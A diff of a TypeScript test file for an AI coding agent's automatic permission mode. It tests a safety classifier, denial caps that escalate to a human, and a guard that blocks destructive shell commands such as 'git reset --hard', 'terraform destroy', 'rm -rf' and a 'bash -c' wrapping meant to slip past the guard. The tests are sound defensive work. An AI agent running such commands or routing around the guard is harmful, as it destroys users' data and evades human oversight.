+    expect(first.result.kind).toBe('blocked');
+    if (first.result.kind === 'blocked') {
+      expect(first.result.errorMessage).toContain(
+        'Blocked by auto mode policy',
+      );
+      expect(first.result.reason).toBe('classifier_blocked');
+    }
+
+    const capped = apply(verdict(), counters(2, 0, 2, 0), 'fp-2');
+    expect(capped.result.kind).toBe('fallback');
+    if (capped.result.kind === 'fallback') {
+      expect(capped.result.reason).toBe('consecutive_block');
+      expect(capped.result.message).toContain('consecutive denial limit');
+    }
+  });
+
+  it('hard-blocks destructive commands and escalates with requiresHumanDecision=true at cap', () => {
+    const first = apply(
+      { via: 'blocked:destructive-command', reason: 'git reset --hard' },
+      counters(0, 0, 0, 0),
+      'fp-dest-1',
+    );
+    expect(first.result.kind).toBe('blocked');
+    if (first.result.kind === 'blocked') {
+      expect(first.result.errorMessage).toContain('git reset --hard');
+      expect(first.result.reason).toBe('classifier_blocked');
+    }
+
+    const capped = apply(
+      { via: 'blocked:destructive-command', reason: 'git reset --hard' },
+      counters(2, 0, 2, 0),
+      'fp-dest-2',
+    );
+    expect(capped.result).toMatchObject({
+      kind: 'fallback',
+      reason: 'consecutive_block',
+      requiresHumanDecision: true,
+    });
+  });
+
+  it('falls back to manual approval when classifier is unavailable', () => {
+    const { result } = apply(
+      verdict({ unavailable: true, reason: 'timeout' }),
+      counters(0, 0, 0, 0),
+    );
+    expect(result.kind).toBe('fallback');
+    if (result.kind === 'fallback') {
+      expect(result.reason).toBe('classifier_unavailable');
+      expect(result.message).toContain('timeout');
+    }
+  });
+
+  it('consumes pendingManualRetryFingerprint on fallback', () => {
+    const fp = getAutoModeActionFingerprint(
       ToolNames.SHELL,
-      ToolNames.EDIT,
-      ToolNames.WRITE_FILE,
-      ToolNames.WEB_FETCH,
-      ToolNames.AGENT,
-      ToolNames.SKILL,
-      ToolNames.READ_FILE,
-    ]) {
-      expect(shouldRunAutoModeForCall(ApprovalMode.AUTO, tool)).toBe(true);
-    }
+      { command: 'rm -rf foo' },
+      PROJECT,
+    );
+    const config = {
+      getAutoModeDenialState: () => ({
+        ...counters(1, 0, 1, 0),
+        pendingManualRetryFingerprint: fp,
+      }),
+      setAutoModeDenialState: vi.fn(),
+    } as unknown as Config;
+    const prepared = prepareAutoModeFallback(config, fp);
+    expect(prepared.fallback).toEqual({
+      fallback: true,
+      reason: 'classifier_blocked_retry',
+    });
+
+    const outcome = applyAutoModeDecision(
+      { via: 'fallback', reason: 'classifier_blocked_retry' },
+      config,
+      prepared.denialState,
+      fp,
+    );
+    expect(outcome.kind).toBe('fallback');
+    expect(config.setAutoModeDenialState).toHaveBeenCalledWith(
+      counters(1, 0, 1, 0),
+    );
   });
 
-  it('excludes ASK_USER_QUESTION even under AUTO — must always reach the user', () => {
+  it('computes permission-denied hook helpers and confirmation decoration', () => {
+    const blockedVerdict = verdict();
+    expect(
+      shouldFirePermissionDeniedForAutoMode(blockedVerdict, {
+        kind: 'blocked',
+        errorMessage: formatClassifierBlockMessage(blockedVerdict),
+        reason: 'classifier_blocked',
+      }),
+    ).toBe(true);
+    expect(getAutoModePermissionDeniedReason(blockedVerdict)).toBe(
+      'classifier_blocked',
+    );
+    expect(
+      formatClassifierUnavailableFallbackMessage(
+        verdict({ unavailable: true, reason: '503' }),
+      ),
+    ).toContain('503');
+
+    const decorated = decorateClassifierUnavailableConfirmation(
+      {
+        type: 'exec',
+        title: 'Confirm',
+        command: 'rm a',
+        rootCommand: 'rm',
+        onConfirm: vi.fn(),
+      },
+      'Unavailable',
+    );
+    expect(decorated.autoModeFallback).toEqual({
+      reason: 'classifier_unavailable',
+      message: 'Unavailable',
+    });
+    expect('hideAlwaysAllow' in decorated && decorated.hideAlwaysAllow).toBe(
+      true,
+    );
+
+    const askUserDecorated = decorateAutoModeFallbackConfirmation(
+      {
+        type: 'ask_user_question',
+        title: 'Q',
+        questions: [],
+        onConfirm: vi.fn(),
+      },
+      'consecutive_block',
+      'Fallback',
+    );
+    expect('hideAlwaysAllow' in askUserDecorated).toBe(false);
+  });
+
+  it('supplies default fallback messages for external_write and external_directory', () => {
+    expect(
+      apply({ via: 'fallback', reason: 'external_write' }, counters(0, 0, 0, 0))
+        .result,
+    ).toEqual({
+      kind: 'fallback',
+      reason: 'external_write',
+      message:
+        'Writes outside the workspace require manual approval in AUTO mode.',
+    });
+    expect(
+      apply(
+        { via: 'fallback', reason: 'external_directory' },
+        counters(0, 0, 0, 0),
+      ).result,
+    ).toEqual({
+      kind: 'fallback',
+      reason: 'external_directory',
+      message:
+        'Commands outside the workspace require manual approval in AUTO mode.',
+    });
+  });
+});
+
+describe('shouldRunAutoModeForCall & shouldClassifyAllShellForAutoMode', () => {
+  it('excludes interactive inverse tools and non-AUTO modes', () => {
+    expect(shouldRunAutoModeForCall(ApprovalMode.AUTO, ToolNames.SHELL)).toBe(
+      true,
+    );
+    expect(
+      shouldRunAutoModeForCall(ApprovalMode.DEFAULT, ToolNames.SHELL),
+    ).toBe(false);
     expect(
       shouldRunAutoModeForCall(ApprovalMode.AUTO, ToolNames.ASK_USER_QUESTION),
     ).toBe(false);
-  });
-
-  it('excludes EXIT_PLAN_MODE even under AUTO — plan exits are operator-driven', () => {
     expect(
       shouldRunAutoModeForCall(ApprovalMode.AUTO, ToolNames.EXIT_PLAN_MODE),
     ).toBe(false);
-  });
-
-  it('excludes ENTER_PLAN_MODE even under AUTO — plan entries are always allowed without classification', () => {
     expect(
       shouldRunAutoModeForCall(ApprovalMode.AUTO, ToolNames.ENTER_PLAN_MODE),
     ).toBe(false);
   });
 
-  it('returns false for unknown tool names when not in AUTO', () => {
-    expect(shouldRunAutoModeForCall(ApprovalMode.DEFAULT, 'unknown_tool')).toBe(
-      false,
+  it('checks classifyAllShell only for shell-like tools', () => {
+    const cfg = makeConfig([PROJECT], { classifyAllShell: true });
+    expect(shouldClassifyAllShellForAutoMode(ToolNames.SHELL, cfg)).toBe(true);
+    expect(shouldClassifyAllShellForAutoMode(ToolNames.MONITOR, cfg)).toBe(
+      true,
     );
-  });
-});
-
-// ─── shouldClassifyAllShellForAutoMode ────────────────────────────────────
-
-describe('shouldClassifyAllShellForAutoMode', () => {
-  function configWithClassifyAllShell(enabled: boolean): Config {
-    return {
-      getAutoModeSettings: () => ({ classifyAllShell: enabled }),
-    } as unknown as Config;
-  }
-
-  it('returns true for Shell when classifyAllShell is enabled', () => {
-    expect(
-      shouldClassifyAllShellForAutoMode(
-        ToolNames.SHELL,
-        configWithClassifyAllShell(true),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns true for Monitor when classifyAllShell is enabled', () => {
-    expect(
-      shouldClassifyAllShellForAutoMode(
-        ToolNames.MONITOR,
-        configWithClassifyAllShell(true),
-      ),
-    ).toBe(true);
-  });
-
-  it('returns false for Shell when classifyAllShell is disabled', () => {
-    expect(
-      shouldClassifyAllShellForAutoMode(
-        ToolNames.SHELL,
-        configWithClassifyAllShell(false),
-      ),
-    ).toBe(false);
-  });
-
-  it('returns false for non-shell tools even when classifyAllShell is enabled', () => {
-    for (const tool of [
-      ToolNames.EDIT,
-      ToolNames.WRITE_FILE,
-      ToolNames.READ_FILE,
-      ToolNames.WEB_FETCH,
-    ]) {
-      expect(
-        shouldClassifyAllShellForAutoMode(
-          tool,
-          configWithClassifyAllShell(true),
-        ),
-      ).toBe(false);
-    }
-  });
-
-  it('returns false when classifyAllShell is undefined (default)', () => {
-    const config = {
-      getAutoModeSettings: () => ({}),
-    } as unknown as Config;
-    expect(shouldClassifyAllShellForAutoMode(ToolNames.SHELL, config)).toBe(
-      false,
-    );
-  });
-});
-
-// ─── L5.2.5 destructive command guard integration ────────────────────────
-
-describe('evaluateAutoMode — L5.2.5 destructive command guard', () => {
-  const cwd = '/Users/test/project';
-  const baseConfig = makeConfig([cwd]);
-
-  beforeEach(() => {
-    clearSessionCommits();
-  });
-
-  it('blocks git reset --hard via shell tool before classifier', async () => {
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.SHELL, command: 'git reset --hard' },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [{ role: 'user', parts: [{ text: 'fix the bug' }] }],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision.via).toBe('blocked:destructive-command');
-    if (decision.via === 'blocked:destructive-command') {
-      expect(decision.reason).toContain('git reset --hard');
-    }
-  });
-
-  it('blocks terraform destroy via shell tool', async () => {
-    const decision = await evaluateAutoMode({
-      ctx: {
-        toolName: ToolNames.SHELL,
-        command: 'terraform destroy',
-      },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [{ role: 'user', parts: [{ text: 'update infra' }] }],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision.via).toBe('blocked:destructive-command');
-  });
-
-  it('allows destructive commands when user explicitly mentions discard', async () => {
-    // With "discard" in the prompt, the guard should NOT block.
-    // The call will fall through to the classifier (which is mocked away
-    // here — we just verify it doesn't get blocked:destructive-command).
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.SHELL, command: 'git reset --hard' },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [
-        {
-          role: 'user',
-          parts: [{ text: 'discard all local changes and reset' }],
-        },
-      ],
-      config: baseConfig,
-      signal: new AbortController().signal,
-      skipClassifierReason: 'total_denial',
-    });
-    // Should NOT be blocked:destructive-command; instead falls through
-    // to fallback because we set skipClassifierReason.
-    expect(decision.via).not.toBe('blocked:destructive-command');
-  });
-
-  it('does not block non-shell tools', async () => {
-    const decision = await evaluateAutoMode({
-      ctx: { toolName: ToolNames.READ_FILE, filePath: '/any/file.txt' },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [{ role: 'user', parts: [{ text: 'read the file' }] }],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision.via).toBe('fast-path:allowlist');
-  });
-
-  it('blocks shell indirection: bash -c "git reset --hard"', async () => {
-    const decision = await evaluateAutoMode({
-      ctx: {
-        toolName: ToolNames.SHELL,
-        command: 'bash -c "git reset --hard"',
-      },
-      pmForcedAsk: false,
-      toolParams: {},
-      messages: [{ role: 'user', parts: [{ text: 'fix something' }] }],
-      config: baseConfig,
-      signal: new AbortController().signal,
-    });
-    expect(decision.via).toBe('blocked:destructive-command');
-  });
-
-  it('applyAutoModeDecision handles blocked:destructive-command', () => {
-    const setAutoModeDenialState = vi.fn();
-    const denialState = {
-      consecutiveBlock: 0,
-      consecutiveUnavailable: 0,
-      totalBlock: 0,
-      totalUnavailable: 0,
-    };
-    const result = applyAutoModeDecision(
-      {
-        via: 'blocked:destructive-command',
-        reason: 'Blocked destructive git command',
-      },
-      { setAutoModeDenialState } as unknown as Config,
-      denialState,
-    );
-    expect(result.kind).toBe('blocked');
-    if (result.kind === 'blocked') {
-      expect(result.errorMessage).toContain('Blocked destructive git command');
-      expect(result.errorMessage).toContain('Do not try to complete');
-    }
-    expect(setAutoModeDenialState).toHaveBeenCalled();
+    expect(shouldClassifyAllShellForAutoMode(ToolNames.EDIT, cfg)).toBe(false);
   });
 });
